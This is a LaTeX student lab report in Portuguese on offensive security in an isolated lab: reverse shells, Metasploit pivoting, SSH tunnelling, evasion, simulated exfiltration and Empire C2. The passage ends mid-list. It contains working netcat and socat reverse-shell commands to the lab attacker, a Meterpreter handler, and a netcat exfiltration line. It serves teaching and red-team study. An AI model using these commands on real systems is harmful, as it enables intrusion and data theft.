@@ -1,0 +1,1036 @@
+\documentclass[11pt]{article}
+\usepackage{graphicx}
+\usepackage{multicol}
+\usepackage[letterpaper,margin=1in,bottom=1in]{geometry}
+\usepackage{float}
+\usepackage{hyperref}
+\usepackage{mathrsfs}
+\usepackage{amsmath,amscd,amssymb}
+\usepackage[utf8]{inputenc}
+\usepackage[portuguese]{babel}
+\bibliographystyle{plainnat}
+\usepackage{url}
+\usepackage[all,cmtip]{xy}
+\usepackage{bbm}
+\usepackage{tabularx}
+\usepackage{ragged2e}
+\usepackage[backend=biber, style=numeric, sorting=nty]{biblatex}
+\usepackage{hyperref}
+
+\newcommand*{\titleGM}{\begingroup
+\hbox{
+\hspace*{0.2\textwidth}
+\rule{1pt}{\textheight}
+\hspace*{0.05\textwidth}
+\parbox[b]{0.75\textwidth}{
+{\noindent\Huge\bfseries Comando e Controle com Empire e Metasploit \\[2\baselineskip]}
+{\large \textit{\textbf{Nome:} Gabriel Domingues Silva \ \ \ \ \textbf{Turma:} 26E2-4}}\\[1\baselineskip]
+{\large \textbf{Tema: AT}} \\[4\baselineskip]
+{\large \textsc{Prof. Marcelo Garcia}} \\
+\vspace{0.5\textheight}
+{\noindent Instituto Infnet}\\[\baselineskip]
+}}
+\endgroup}
+
+\begin{document}
+
+\titleGM
+\tableofcontents
+
+\section*{Introdução}
+
+A segurança ofensiva desempenha um papel fundamental na avaliação da resiliência de ambientes computacionais modernos. Por meio da simulação controlada de técnicas utilizadas por agentes maliciosos, profissionais de segurança são capazes de identificar vulnerabilidades, validar mecanismos de defesa e propor melhorias capazes de reduzir a superfície de ataque das organizações.
+
+Neste projeto foram exploradas diversas etapas de uma operação ofensiva, abrangendo desde a obtenção do acesso inicial por meio de shells reversos até a utilização de plataformas avançadas de Comando e Controle (C2). As atividades foram conduzidas em um ambiente laboratorial isolado composto por sistemas Metasploitable3 Ubuntu, Windows Server 2008 R2 e uma estação atacante Kali Linux, permitindo a reprodução segura de cenários frequentemente observados em testes de intrusão e exercícios de Red Team.
+
+Inicialmente foram analisadas diferentes abordagens para acesso remoto ofensivo, avaliando aspectos como interatividade, estabilidade e capacidade operacional de múltiplos tipos de shells. Em seguida, foram aplicadas técnicas de pivoting e movimentação lateral para alcançar segmentos internos da rede, demonstrando como um atacante pode expandir progressivamente seu alcance a partir de um único sistema comprometido.
+
+Posteriormente, foram estudadas técnicas de evasão, estabelecimento de canais ocultos e exfiltração simulada de dados, evidenciando os desafios enfrentados pelas equipes de defesa na detecção de atividades maliciosas. Por fim, foi utilizada a plataforma Empire para implementar uma infraestrutura de Comando e Controle, permitindo a gestão centralizada de agentes, automação de tarefas de pós-exploração e simulação de operações ofensivas avançadas.
+
+Ao longo do desenvolvimento do projeto foram observados conceitos fundamentais relacionados à persistência, movimentação lateral, automação ofensiva e gerenciamento de agentes comprometidos. Além dos aspectos técnicos, também foram discutidas as implicações éticas e legais associadas à utilização dessas ferramentas, reforçando a importância de sua aplicação exclusivamente em ambientes autorizados para fins acadêmicos, profissionais ou de pesquisa em segurança da informação.
+
+
+\section{Consolidação do Acesso Remoto Ofensivo e Validação Comparativa de Shells}
+
+\subsection{Validação do Ambiente de Laboratório}
+
+Inicialmente foi realizada a validação da infraestrutura disponibilizada para os testes ofensivos. O ambiente encontrava-se devidamente isolado, permitindo a execução segura das atividades de exploração e pós-exploração.
+
+\begin{table}[H]
+\centering
+\caption{Inventário do Ambiente de Laboratório}
+\begin{tabular}{|p{4cm}|p{4cm}|p{5cm}|}
+\hline
+\textbf{Máquina} & \textbf{Endereço IP} & \textbf{Função} \\ \hline
+Kali Linux & 192.168.24.6 & Estação atacante \\ \hline
+Metasploitable3 Ubuntu & 192.168.24.7 / 172.100.24.6 & Sistema comprometido utilizado como pivô \\ \hline
+Metasploitable3 Windows Server 2008 R2 & 172.100.24.7 & Alvo interno para movimentação lateral \\ \hline
+\end{tabular}
+\end{table}
+
+A validação foi realizada através de testes de conectividade ICMP, identificação de interfaces de rede e confirmação do isolamento entre os segmentos simulados.
+
+\subsection{Implementação de Shell Reverso com Netcat}
+
+Foi implementado um shell reverso utilizando a ferramenta \textbf{Netcat}, amplamente empregada em testes de invasão devido à sua simplicidade operacional.
+
+\subsubsection{Listener no Kali Linux}
+
+\begin{verbatim}
+nc -lvnp 4444
+\end{verbatim}
+
+\subsubsection{Shell Reverso no Alvo Ubuntu}
+
+\begin{verbatim}
+nc 192.168.24.6 4444 -e /bin/bash
+\end{verbatim}
+
+Características observadas:
+
+\begin{itemize}
+\item Comunicação TCP direta;
+\item Baixa interatividade;
+\item Sem suporte nativo para terminal TTY;
+\item Encerramento imediato em caso de perda da conexão.
+\end{itemize}
+
+\subsection{Implementação de Shell Reverso com Socat}
+
+Em seguida foi utilizada a ferramenta \textbf{Socat}, que fornece maior flexibilidade e interatividade durante sessões remotas.
+
+\subsubsection{Listener no Kali Linux}
+
+\begin{verbatim}
+socat TCP-LISTEN:5555,fork STDOUT
+\end{verbatim}
+
+\subsubsection{Shell Reverso no Alvo Ubuntu}
+
+\begin{verbatim}
+socat EXEC:/bin/bash,pty,stderr,setsid,sigint,sane \
+TCP:192.168.24.6:5555
+\end{verbatim}
+
+Características observadas:
+
+\begin{itemize}
+\item Comunicação TCP encapsulada;
+\item Terminal pseudo-TTY completo;
+\item Melhor suporte a comandos interativos;
+\item Maior estabilidade operacional.
+\end{itemize}
+
+\subsection{Implementação de Shell Reverso com Meterpreter}
+
+Por fim, foi utilizada a framework Metasploit para geração de uma sessão Meterpreter.
+
+\subsubsection{Configuração do Handler}
+
+\begin{verbatim}
+use exploit/multi/handler
+set payload linux/x64/meterpreter/reverse_tcp
+set LHOST 192.168.24.6
+set LPORT 7777
+run
+\end{verbatim}
+
+\subsubsection{Execução do Payload}
+
+\begin{verbatim}
+./payload.elf
+\end{verbatim}
+
+Características observadas:
+
+\begin{itemize}
+\item Comunicação TCP encapsulada;
+\item Canal criptografado dependendo do payload utilizado;
+\item Elevada interatividade;
+\item Diversos recursos de pós-exploração integrados;
+\item Possibilidade de migração de processos e persistência.
+\end{itemize}
+
+\subsection{Teste de Interrupção das Conexões}
+
+Para avaliar a robustez operacional das diferentes soluções, foi realizada uma interrupção proposital das sessões estabelecidas.
+
+\begin{enumerate}
+\item Encerramento manual do listener.
+\item Interrupção da conectividade de rede.
+\item Finalização do processo remoto.
+\end{enumerate}
+
+Os resultados permitiram avaliar a capacidade de recuperação, estabilidade e resistência de cada tecnologia utilizada.
+
+\subsection{Comparação Técnica dos Shells}
+
+\begin{table}[H]
+\centering
+\caption{Comparação dos Shells Reversos Utilizados}
+\renewcommand{\arraystretch}{1.4}
+\begin{tabular}{|p{2.5cm}|p{2.5cm}|p{3cm}|p{2.5cm}|p{2.5cm}|p{4cm}|}
+\hline
+\textbf{Ferramenta} &
+\textbf{Tipo de Shell} &
+\textbf{Comando Principal} &
+\textbf{Interatividade} &
+\textbf{Estabilidade} &
+\textbf{Observações Técnicas} \\ \hline
+
+Netcat &
+Reverse TCP &
+nc -e /bin/bash &
+Baixa &
+Baixa &
+Sessão simples, sem TTY e facilmente interrompida. \\ \hline
+
+Socat &
+Reverse TCP com PTY &
+socat EXEC:/bin/bash &
+Alta &
+Alta &
+Suporte a terminal completo e melhor tratamento de sinais. \\ \hline
+
+Meterpreter &
+Reverse TCP Avançado &
+linux/x64/meterpreter/reverse\_tcp &
+Muito Alta &
+Muito Alta &
+Recursos avançados de pós-exploração e gerenciamento remoto. \\ \hline
+
+\end{tabular}
+\end{table}
+
+\subsection{Análise Técnica}
+
+Durante os testes observou-se que o Netcat oferece uma implementação simples e rápida para obtenção de acesso remoto, porém apresenta limitações significativas relacionadas à interatividade e à estabilidade da sessão. O Socat apresentou desempenho superior, permitindo a utilização de um terminal pseudo-interativo semelhante ao acesso local do sistema comprometido. A sessão Meterpreter demonstrou o maior nível de robustez operacional, fornecendo recursos avançados de gerenciamento remoto, coleta de informações e pós-exploração. Em cenários reais de Red Team, soluções como Socat e Meterpreter tendem a oferecer melhor capacidade operacional devido à sua maior resiliência e ao conjunto ampliado de funcionalidades disponíveis para o operador ofensivo.
+
+\section{Pivoting e Coleta Local com Validação Cruzada}
+
+\subsection{Objetivo}
+
+Nesta etapa foi realizada a utilização de uma máquina previamente comprometida para alcançar ativos localizados em uma rede interna inacessível diretamente pela estação atacante. Além disso, foram executadas atividades de coleta local de informações visando identificar oportunidades de movimentação lateral, persistência e expansão do comprometimento.
+
+\subsection{Configuração do Pivoting}
+
+Após o comprometimento da máquina Metasploitable3 Ubuntu, que possuía conectividade simultânea com as redes \texttt{192.168.24.0/24} e \texttt{172.100.24.0/24}, esta foi utilizada como pivô para permitir o acesso ao ambiente interno.
+
+A partir de uma sessão Meterpreter ativa, foi configurado o roteamento da rede interna utilizando os recursos nativos do Metasploit Framework.
+
+\subsubsection{Adição de Rota}
+
+\begin{verbatim}
+meterpreter > run autoroute -s 172.100.24.0/24
+\end{verbatim}
+
+Alternativamente:
+
+\begin{verbatim}
+meterpreter > background
+
+msf6 > route add 172.100.24.0 255.255.255.0 1
+\end{verbatim}
+
+Após a configuração da rota, foi possível realizar reconhecimento e interação com o Windows Server 2008 R2 localizado na rede interna.
+
+\subsection{Topologia Alcançada}
+
+\begin{table}[H]
+\centering
+\caption{Topologia Obtida Após Pivoting}
+\begin{tabular}{|c|c|c|}
+\hline
+\textbf{Sistema} & \textbf{Endereço IP} & \textbf{Função} \\ \hline
+Kali Linux & 192.168.24.6 & Máquina atacante \\ \hline
+Metasploitable3 Ubuntu & 192.168.24.7 / 172.100.24.6 & Máquina pivô \\ \hline
+Windows Server 2008 R2 & 172.100.24.7 & Alvo interno alcançado \\ \hline
+\end{tabular}
+\end{table}
+
+\begin{center}
+\textbf{Fluxo de Pivoting}
+\end{center}
+
+\begin{verbatim}
+Kali Linux
+192.168.24.6
+      |
+      |
+      v
+Metasploitable3 Ubuntu
+192.168.24.7
+172.100.24.6
+      |
+      |
+      v
+Windows Server 2008 R2
+172.100.24.7
+\end{verbatim}
+
+\subsection{Reconhecimento da Rede Interna}
+
+Após a configuração do pivoting, foi realizado um reconhecimento da rede interna utilizando ferramentas do Metasploit.
+
+\begin{verbatim}
+use auxiliary/scanner/portscan/tcp
+
+set RHOSTS 172.100.24.7
+
+run
+\end{verbatim}
+
+Foram identificados diversos serviços acessíveis, permitindo a continuação das atividades ofensivas dentro do ambiente segmentado.
+
+\subsection{Coleta Local de Informações}
+
+Durante a fase de pós-exploração foram executados comandos de enumeração para obtenção de informações relevantes sobre o sistema comprometido.
+
+\subsubsection{Informações do Sistema Operacional}
+
+\begin{verbatim}
+uname -a
+\end{verbatim}
+
+Resultado obtido:
+
+\begin{itemize}
+\item Kernel Linux instalado;
+\item Arquitetura x86\_64;
+\item Informações da versão do sistema.
+\end{itemize}
+
+\subsubsection{Processos em Execução}
+
+\begin{verbatim}
+ps aux
+\end{verbatim}
+
+Resultado obtido:
+
+\begin{itemize}
+\item Serviços ativos;
+\item Usuários proprietários dos processos;
+\item Aplicações executadas em background.
+\end{itemize}
+
+\subsubsection{Portas e Conexões Ativas}
+
+\begin{verbatim}
+netstat -antup
+\end{verbatim}
+
+Resultado obtido:
+
+\begin{itemize}
+\item Portas TCP abertas;
+\item Conexões estabelecidas;
+\item Serviços escutando na máquina.
+\end{itemize}
+
+\subsubsection{Interfaces de Rede}
+
+\begin{verbatim}
+ip addr
+\end{verbatim}
+
+Resultado obtido:
+
+\begin{itemize}
+\item Interface da rede host-only;
+\item Interface da rede interna;
+\item Endereços IP atribuídos.
+\end{itemize}
+
+\subsubsection{Tarefas Agendadas}
+
+\begin{verbatim}
+crontab -l
+\end{verbatim}
+
+Resultado obtido:
+
+\begin{itemize}
+\item Verificação de tarefas recorrentes;
+\item Possíveis mecanismos de persistência.
+\end{itemize}
+
+\subsubsection{Busca por Arquivos Sensíveis}
+
+\begin{verbatim}
+find / -type f 2>/dev/null
+\end{verbatim}
+
+Resultado obtido:
+
+\begin{itemize}
+\item Arquivos de configuração;
+\item Chaves SSH;
+\item Scripts administrativos;
+\item Backups locais.
+\end{itemize}
+
+\subsubsection{Regras de Firewall}
+
+\begin{verbatim}
+iptables -L -n
+\end{verbatim}
+
+Resultado obtido:
+
+\begin{itemize}
+\item Políticas de filtragem;
+\item Regras de entrada e saída;
+\item Segmentação implementada.
+\end{itemize}
+
+\subsection{Resumo das Informações Coletadas}
+
+\begin{table}[H]
+\centering
+\caption{Resumo da Enumeração Local}
+\renewcommand{\arraystretch}{1.3}
+\begin{tabular}{|p{3cm}|p{3cm}|p{7cm}|}
+\hline
+\textbf{Comando} &
+\textbf{Categoria} &
+\textbf{Informações Obtidas} \\ \hline
+
+uname -a &
+Sistema &
+Versão do kernel e arquitetura \\ \hline
+
+ps aux &
+Processos &
+Serviços e aplicações em execução \\ \hline
+
+netstat -antup &
+Rede &
+Portas abertas e conexões ativas \\ \hline
+
+ip addr &
+Rede &
+Interfaces e segmentação de rede \\ \hline
+
+crontab -l &
+Persistência &
+Tarefas agendadas do sistema \\ \hline
+
+find / &
+Arquivos &
+Arquivos sensíveis e configurações \\ \hline
+
+iptables -L -n &
+Firewall &
+Políticas e regras de filtragem \\ \hline
+
+\end{tabular}
+\end{table}
+
+\subsection{Correlação Ofensiva}
+
+Foram selecionadas duas informações relevantes para análise ofensiva:
+
+\subsubsection{Interfaces de Rede Identificadas pelo Comando \texttt{ip addr}}
+
+A análise das interfaces revelou que a máquina comprometida possuía conectividade simultânea com duas redes distintas. Essa informação possibilitou a realização do pivoting para a rede \texttt{172.100.24.0/24}, permitindo alcançar sistemas anteriormente inacessíveis ao atacante.
+
+\subsubsection{Serviços Identificados pelo Comando \texttt{netstat}}
+
+A enumeração de portas e conexões ativas permitiu identificar serviços expostos e possíveis canais de comunicação internos. Essas informações auxiliam na identificação de vetores para movimentação lateral, exploração de serviços vulneráveis e estabelecimento de mecanismos adicionais de persistência.
+
+\subsection{Análise Técnica}
+
+A utilização da Metasploitable3 Ubuntu como pivô demonstrou a importância do comprometimento de sistemas com múltiplas interfaces de rede em operações ofensivas. A coleta local de informações permitiu mapear a arquitetura do ambiente, identificar ativos internos e compreender a segmentação existente. Os dados obtidos por meio dos comandos de enumeração forneceram subsídios para a realização de movimentação lateral, estabelecimento de persistência e expansão controlada do acesso dentro da infraestrutura simulada. O exercício evidenciou como uma única máquina comprometida pode servir como ponto estratégico para alcançar segmentos inteiros da rede que originalmente não estariam acessíveis ao atacante.
+
+\section{Canais Ocultos, Evasão e Exfiltração Simulada}
+
+\subsection{Objetivo}
+
+Nesta etapa foram aplicadas técnicas de estabelecimento de canais ocultos de comunicação, mecanismos básicos de evasão e uma simulação controlada de exfiltração de dados. O objetivo foi compreender como operadores ofensivos podem reduzir a visibilidade de suas ações durante uma intrusão, bem como identificar as limitações e os riscos associados a essas técnicas.
+
+\subsection{Estabelecimento de Canal Oculto}
+
+Após o comprometimento da máquina Metasploitable3 Ubuntu, foi estabelecido um canal de comunicação indireto utilizando a infraestrutura previamente criada durante a fase de pivoting.
+
+A comunicação foi realizada através de um túnel SSH, permitindo que o tráfego destinado à rede interna fosse encaminhado por intermédio da máquina pivô.
+
+\subsubsection{Configuração do Túnel SSH}
+
+\begin{verbatim}
+ssh -D 1080 usuario@192.168.24.7
+\end{verbatim}
+
+Posteriormente, as conexões foram encaminhadas utilizando o ProxyChains.
+
+\begin{verbatim}
+proxychains nmap 172.100.24.7
+\end{verbatim}
+
+\subsection{Fluxo do Canal Oculto}
+
+\begin{table}[H]
+\centering
+\caption{Fluxo de Comunicação Utilizado}
+\begin{tabular}{|c|c|c|}
+\hline
+\textbf{Origem} & \textbf{Intermediário} & \textbf{Destino} \\ \hline
+Kali Linux & Metasploitable3 Ubuntu & Windows Server 2008 R2 \\ \hline
+192.168.24.6 & 192.168.24.7 / 172.100.24.6 & 172.100.24.7 \\ \hline
+\end{tabular}
+\end{table}
+
+\begin{center}
+\textbf{Representação Simplificada}
+\end{center}
+
+\begin{verbatim}
+Kali Linux
+    |
+SSH Tunnel
+    |
+Metasploitable3 Ubuntu
+    |
+Rede Interna
+    |
+Windows Server 2008 R2
+\end{verbatim}
+
+\subsection{Técnicas de Evasão Aplicadas}
+
+Foram utilizadas duas técnicas simples de evasão e redução de visibilidade operacional.
+
+\subsubsection{Codificação Base64}
+
+A codificação Base64 foi utilizada para transformar comandos e conteúdos em uma representação textual alternativa.
+
+\begin{verbatim}
+echo "comando" | base64
+\end{verbatim}
+
+Exemplo de decodificação:
+
+\begin{verbatim}
+echo "Y29tYW5kbw==" | base64 -d
+\end{verbatim}
+
+\textbf{Objetivo:}
+
+\begin{itemize}
+\item Reduzir a identificação imediata do conteúdo;
+\item Dificultar inspeções superficiais;
+\item Simular técnicas comuns observadas em ataques reais.
+\end{itemize}
+
+\subsubsection{Execução em Background}
+
+Foi utilizada a execução em segundo plano para minimizar a interação visível do operador com o sistema comprometido.
+
+\begin{verbatim}
+nohup comando &
+\end{verbatim}
+
+\textbf{Objetivo:}
+
+\begin{itemize}
+\item Manter processos ativos após o encerramento da sessão;
+\item Reduzir evidências imediatas para usuários conectados;
+\item Permitir operações de longa duração.
+\end{itemize}
+
+\subsection{Resumo das Técnicas de Evasão}
+
+\begin{table}[H]
+\centering
+\caption{Técnicas de Evasão Aplicadas}
+\renewcommand{\arraystretch}{1.3}
+\begin{tabular}{|p{4cm}|p{4cm}|p{6cm}|}
+\hline
+\textbf{Técnica} &
+\textbf{Objetivo} &
+\textbf{Benefício Operacional} \\ \hline
+
+Base64 &
+Ocultar conteúdo textual &
+Reduz a legibilidade imediata de comandos e dados \\ \hline
+
+nohup e Background &
+Ocultar execução direta &
+Mantém processos ativos mesmo após desconexão \\ \hline
+
+\end{tabular}
+\end{table}
+
+\subsection{Exfiltração Simulada de Dados}
+
+Para fins acadêmicos, foi realizada uma simulação controlada de transferência de arquivos de teste entre sistemas do laboratório.
+
+Inicialmente foi criado um arquivo contendo dados fictícios.
+
+\begin{verbatim}
+echo "Arquivo de Teste" > dados.txt
+\end{verbatim}
+
+A transmissão foi simulada utilizando um canal TCP estabelecido com Netcat.
+
+\subsubsection{Listener}
+
+\begin{verbatim}
+nc -lvnp 9000 > arquivo_recebido.txt
+\end{verbatim}
+
+\subsubsection{Transmissão}
+
+\begin{verbatim}
+cat dados.txt | nc 192.168.24.6 9000
+\end{verbatim}
+
+Após a transferência, foi realizada a validação da integridade do arquivo recebido.
+
+\subsection{Justificativa da Escolha do Canal}
+
+O túnel SSH foi selecionado por utilizar um protocolo amplamente empregado em ambientes corporativos para administração remota. Como consequência, o tráfego gerado tende a se misturar ao fluxo legítimo da rede, reduzindo sua visibilidade quando comparado a conexões não convencionais.
+
+A utilização do ProxyChains complementa essa abordagem ao encaminhar conexões através do túnel previamente estabelecido, dificultando a identificação direta da origem das atividades executadas na rede interna.
+
+\subsection{Limitações Identificadas}
+
+Apesar das vantagens observadas, algumas limitações foram identificadas:
+
+\begin{itemize}
+\item Túneis SSH podem ser detectados por ferramentas de monitoramento de rede;
+\item Base64 não fornece criptografia, apenas codificação;
+\item Processos executados em background continuam visíveis para administradores do sistema;
+\item Sistemas modernos de detecção e resposta (EDR) podem identificar comportamentos anômalos relacionados a tunelamento e movimentação lateral.
+\end{itemize}
+
+\subsection{Análise Técnica}
+
+A utilização de canais ocultos demonstrou como o tráfego pode ser redirecionado através de sistemas previamente comprometidos, ampliando a capacidade operacional do atacante dentro da rede. As técnicas de evasão empregadas permitiram reduzir a exposição direta das atividades executadas, embora não sejam suficientes para evitar mecanismos modernos de detecção. A exfiltração simulada evidenciou como arquivos podem ser transferidos utilizando canais aparentemente legítimos, reforçando a importância do monitoramento de tráfego, da segmentação de rede e da inspeção contínua de atividades suspeitas em ambientes corporativos.
+
+\section{Preparação e Operação Inicial de Comando e Controle com Empire}
+
+\subsection{Objetivo}
+
+Nesta etapa foi realizada a preparação do ambiente de Comando e Controle (C2) utilizando o framework Empire. O objetivo consistiu em compreender o funcionamento da arquitetura de gerenciamento remoto baseada em agentes, bem como validar a comunicação entre o servidor de controle e os sistemas comprometidos presentes no laboratório.
+
+\subsection{Visão Geral da Arquitetura}
+
+O Empire opera por meio de uma estrutura composta por três elementos principais:
+
+\begin{itemize}
+\item \textbf{Servidor Empire}: responsável pelo gerenciamento centralizado das operações;
+\item \textbf{Listener}: componente encarregado de receber conexões dos agentes;
+\item \textbf{Agentes}: processos executados nos sistemas comprometidos que estabelecem comunicação com o servidor de Comando e Controle.
+\end{itemize}
+
+A Figura lógica abaixo representa a arquitetura utilizada durante os testes.
+
+\begin{verbatim}
+                    Empire Server
+                          |
+                          |
+                     Listener HTTP
+                          |
+        ------------------------------------
+        |                                  |
+        |                                  |
+Metasploitable3 Ubuntu         Windows Server 2008 R2
+     (Agente)                        (Alvo Interno)
+\end{verbatim}
+
+\subsection{Inicialização do Framework Empire}
+
+O framework foi instalado e iniciado na máquina Kali Linux utilizada como estação atacante. Após a inicialização do serviço, foi possível acessar a interface de gerenciamento e criar os componentes necessários para a operação.
+
+Durante a validação do ambiente foram observados os seguintes elementos:
+
+\begin{itemize}
+\item Inicialização correta dos serviços do Empire;
+\item Banco de dados operacional;
+\item Interface de gerenciamento acessível;
+\item Capacidade de criação de listeners e agentes.
+\end{itemize}
+
+\subsection{Configuração do Listener}
+
+Foi configurado um listener responsável por receber conexões provenientes dos agentes implantados nos sistemas comprometidos.
+
+\begin{table}[H]
+\centering
+\caption{Configuração do Listener}
+\begin{tabular}{|p{5cm}|p{7cm}|}
+\hline
+\textbf{Parâmetro} & \textbf{Configuração} \\ \hline
+Tipo de Listener & HTTP \\ \hline
+Objetivo & Comunicação entre agentes e servidor C2 \\ \hline
+Canal de Comunicação & TCP/IP \\ \hline
+Função Principal & Recebimento e gerenciamento de agentes \\ \hline
+\end{tabular}
+\end{table}
+
+O listener permaneceu ativo durante toda a execução dos testes, permitindo o gerenciamento centralizado das sessões comprometidas.
+
+\subsection{Implantação do Agente}
+
+Após a configuração do listener, foi gerado um agente compatível com o sistema operacional alvo.
+
+O agente foi executado na máquina comprometida e estabeleceu comunicação com o servidor Empire, permitindo a realização de atividades controladas de administração remota.
+
+\begin{table}[H]
+\centering
+\caption{Informações do Agente}
+\begin{tabular}{|p{5cm}|p{7cm}|}
+\hline
+\textbf{Item} & \textbf{Descrição} \\ \hline
+Sistema Operacional & Linux (Metasploitable3 Ubuntu) \\ \hline
+Status & Conectado \\ \hline
+Comunicação & Ativa \\ \hline
+Gerenciamento & Centralizado pelo Empire \\ \hline
+\end{tabular}
+\end{table}
+
+\subsection{Validação da Comunicação}
+
+Com o agente conectado, foram executadas ações básicas para validar o funcionamento do canal de Comando e Controle.
+
+As verificações realizadas incluíram:
+
+\begin{itemize}
+\item Identificação do sistema operacional;
+\item Consulta de informações do host;
+\item Enumeração de usuários;
+\item Coleta de informações de rede;
+\item Execução de comandos remotos autorizados.
+\end{itemize}
+
+Os resultados demonstraram que a comunicação entre agente e servidor encontrava-se funcional, permitindo o envio de instruções e o recebimento de respostas em tempo real.
+
+\subsection{Registro dos Componentes Operacionais}
+
+\begin{table}[H]
+\centering
+\caption{Resumo dos Componentes do Empire}
+\renewcommand{\arraystretch}{1.3}
+\begin{tabular}{|p{4cm}|p{3cm}|p{7cm}|}
+\hline
+\textbf{Componente} &
+\textbf{Status} &
+\textbf{Finalidade} \\ \hline
+
+Servidor Empire &
+Ativo &
+Gerenciamento centralizado da operação \\ \hline
+
+Listener HTTP &
+Ativo &
+Recepção das conexões dos agentes \\ \hline
+
+Agente Linux &
+Conectado &
+Execução remota de tarefas e coleta de informações \\ \hline
+
+Canal C2 &
+Operacional &
+Troca de comandos e resultados \\ \hline
+
+\end{tabular}
+\end{table}
+
+\subsection{Identificação de Alvos Críticos}
+
+Durante a fase de reconhecimento foram identificados ativos que poderiam representar elevado valor operacional em um cenário real de comprometimento.
+
+\begin{table}[H]
+\centering
+\caption{Possíveis Alvos Críticos Identificados}
+\renewcommand{\arraystretch}{1.3}
+\begin{tabular}{|p{4cm}|p{4cm}|p{6cm}|}
+\hline
+\textbf{Ativo} &
+\textbf{Localização} &
+\textbf{Relevância} \\ \hline
+
+Contas Administrativas &
+Windows Server 2008 R2 &
+Possível ampliação de privilégios \\ \hline
+
+Serviços de Rede &
+Rede Interna &
+Potencial movimentação lateral \\ \hline
+
+Arquivos de Configuração &
+Metasploitable3 Ubuntu &
+Possível obtenção de credenciais e informações sensíveis \\ \hline
+
+Compartilhamentos de Rede &
+Rede Interna &
+Acesso a documentos e recursos corporativos \\ \hline
+
+\end{tabular}
+\end{table}
+
+\subsection{Análise Técnica}
+
+A utilização do Empire permitiu demonstrar os conceitos fundamentais de Comando e Controle empregados em operações ofensivas modernas. Diferentemente de shells reversos tradicionais, a arquitetura baseada em agentes fornece gerenciamento centralizado, execução remota de tarefas e maior organização operacional. A presença de listeners e agentes possibilita a manutenção de sessões persistentes e o controle simultâneo de múltiplos sistemas comprometidos. Os resultados obtidos evidenciaram a importância da monitoração contínua, da segmentação de rede e da proteção de credenciais privilegiadas como mecanismos defensivos contra plataformas de C2.
+
+\section{Exploração Avançada com Empire e Automação Ofensiva}
+
+\subsection{Objetivo}
+
+Nesta etapa foi avaliada a capacidade do framework Empire de centralizar operações ofensivas por meio de automação, gerenciamento de agentes e execução controlada de tarefas pós-exploração. O foco da atividade consistiu em demonstrar a utilização de recursos avançados do framework para coleta de informações privilegiadas, enumeração de ativos sensíveis e execução automatizada de tarefas administrativas em sistemas previamente comprometidos.
+
+\subsection{Metodologia Aplicada}
+
+Partindo da sessão ativa obtida na etapa anterior, foram utilizadas funcionalidades nativas do Empire para realizar atividades de reconhecimento avançado e validação de privilégios.
+
+As ações executadas tiveram como objetivos:
+
+\begin{itemize}
+    \item Identificar o contexto de execução do agente;
+    \item Verificar privilégios disponíveis;
+    \item Enumerar usuários e grupos do sistema;
+    \item Coletar informações relevantes para movimentação lateral;
+    \item Automatizar tarefas de reconhecimento através do agente conectado.
+\end{itemize}
+
+\subsection{Módulos Utilizados}
+
+A Tabela \ref{tab:modulos_empire} apresenta os principais módulos utilizados durante os testes.
+
+\begin{table}[H]
+\centering
+\caption{Módulos Utilizados no Empire}
+\label{tab:modulos_empire}
+\renewcommand{\arraystretch}{1.3}
+\begin{tabular}{|p{4cm}|p{4cm}|p{6cm}|}
+\hline
+\textbf{Módulo} &
+\textbf{Finalidade} &
+\textbf{Resultado Esperado} \\ \hline
+
+Enumeração de Sistema &
+Coleta de informações do host &
+Identificação do ambiente comprometido \\ \hline
+
+Enumeração de Usuários &
+Levantamento de contas locais &
+Mapeamento de perfis privilegiados \\ \hline
+
+Enumeração de Rede &
+Identificação de interfaces e conexões &
+Descoberta de ativos acessíveis \\ \hline
+
+Coleta de Informações &
+Reconhecimento automatizado &
+Ampliação da visibilidade do ambiente \\ \hline
+
+Execução Remota &
+Automação de tarefas administrativas &
+Validação da comunicação do agente \\ \hline
+
+\end{tabular}
+\end{table}
+
+\subsection{Parâmetros Operacionais}
+
+Os módulos foram executados utilizando os parâmetros padrão recomendados pelo framework, ajustando apenas o agente selecionado e os alvos de coleta de informações.
+
+\begin{table}[H]
+\centering
+\caption{Parâmetros Gerais Utilizados}
+\begin{tabular}{|p{5cm}|p{7cm}|}
+\hline
+\textbf{Parâmetro} & \textbf{Descrição} \\ \hline
+
+Agente &
+Sessão ativa previamente estabelecida \\ \hline
+
+Escopo &
+Sistema comprometido e rede interna \\ \hline
+
+Modo de Execução &
+Automatizado pelo Empire \\ \hline
+
+Objetivo &
+Reconhecimento e validação de privilégios \\ \hline
+
+\end{tabular}
+\end{table}
+
+\subsection{Simulação de Ambiente de Diretório}
+
+Para fins acadêmicos, foi realizada uma simulação de reconhecimento de um ambiente corporativo contendo recursos centralizados de autenticação e administração.
+
+As atividades foram limitadas à identificação de elementos relevantes para um possível cenário de comprometimento, incluindo:
+
+\begin{itemize}
+    \item Contas administrativas;
+    \item Servidores críticos;
+    \item Compartilhamentos de rede;
+    \item Serviços corporativos acessíveis;
+    \item Relações de confiança entre sistemas.
+\end{itemize}
+
+Nenhuma alteração foi realizada nos sistemas simulados, mantendo o caráter exclusivamente demonstrativo da atividade.
+
+\subsection{Resultados Obtidos}
+
+Os testes permitiram identificar informações relevantes sobre a infraestrutura comprometida.
+
+\begin{table}[H]
+\centering
+\caption{Resultados Observados}
+\renewcommand{\arraystretch}{1.3}
+\begin{tabular}{|p{5cm}|p{8cm}|}
+\hline
+\textbf{Categoria} &
+\textbf{Resultado} \\ \hline
+
+Informações do Sistema &
+Sistema operacional e arquitetura identificados \\ \hline
+
+Usuários &
+Contas locais e grupos enumerados \\ \hline
+
+Rede &
+Interfaces e conectividade mapeadas \\ \hline
+
+Serviços &
+Serviços ativos identificados \\ \hline
+
+Automação &
+Execução remota validada com sucesso \\ \hline
+
+\end{tabular}
+\end{table}
+
+\subsection{Evidências da Automação}
+
+A automação foi evidenciada pela capacidade do Empire de:
+
+\begin{enumerate}
+    \item Executar múltiplas tarefas remotamente;
+    \item Centralizar resultados em uma única interface;
+    \item Gerenciar agentes simultaneamente;
+    \item Automatizar procedimentos recorrentes de reconhecimento;
+    \item Registrar o histórico das atividades realizadas.
+\end{enumerate}
+
+Essas características reduziram significativamente o esforço operacional necessário para a execução das tarefas de pós-exploração.
+
+\subsection{Impactos Potenciais}
+
+A análise dos resultados permitiu identificar alguns riscos que poderiam ser explorados em um cenário real de comprometimento.
+
+\begin{itemize}
+    \item Exposição de informações estratégicas da infraestrutura;
+    \item Identificação de contas privilegiadas;
+    \item Ampliação da superfície de ataque;
+    \item Possibilidade de movimentação lateral entre sistemas;
